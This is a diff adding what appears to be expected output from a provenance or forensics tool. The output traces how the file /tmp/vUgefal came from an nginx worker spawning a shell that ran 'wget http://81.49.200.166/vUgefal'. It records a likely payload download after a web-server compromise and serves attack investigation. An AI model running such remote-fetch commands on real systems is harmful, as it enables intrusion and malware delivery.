@@ -1,0 +1,14 @@
+why /tmp/vUgefal   (1 match: 00000000000000000000000000000005, at 1970-01-01T00:00:00.000004000Z)
+
+NetworkEndpoint 81.49.200.166:80 [root]
+   +- Recv  00:00:00.000  rec#18402119
+      Process 4721 nginx: worker process
+         +- Spawn  00:00:00.000  rec#18419006
+            Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal
+               +- Spawn  00:00:00.000  rec#18419112
+                  Process 4991 wget http://81.49.200.166/vUgefal
+                     +- Write  00:00:00.000  rec#18429372
+                        File /tmp/vUgefal [target]
+
+complete: true   roots: 1   truncated: 0   nodes: 5   edges: 4
+
